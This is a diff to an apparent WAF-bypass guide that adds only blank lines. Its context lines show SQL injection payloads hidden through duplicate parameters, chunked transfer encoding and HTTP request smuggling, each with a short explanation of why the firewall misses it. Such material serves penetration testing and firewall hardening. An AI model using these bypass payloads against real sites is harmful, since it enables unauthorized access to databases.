@@ -103,6 +103,7 @@ GET /page?id=1&id=1%20OR%201=1
 GET /page?id=1&foo=1%20OR%201=1
 GET /page?foo=1%20OR%201=1&id=1
 ```
+
 Some WAFs check only the first parameter. Send the payload in the second.
 
 ### 6. Chunked Transfer Encoding
@@ -118,6 +119,7 @@ SELECT * F
 
 ROM users
 ```
+
 WAF may see two separate requests, neither with a complete payload. Backend reassembles them.
 
 ### 7. HTTP Request Smuggling (WAF Bypass via Desync)
@@ -137,6 +139,7 @@ Content-Length: 33
 
 x=1%20OR%201=1
 ```
+
 WAF sees first request (benign), backend sees second (malicious).
 
 ### 8. Protocol Downgrade
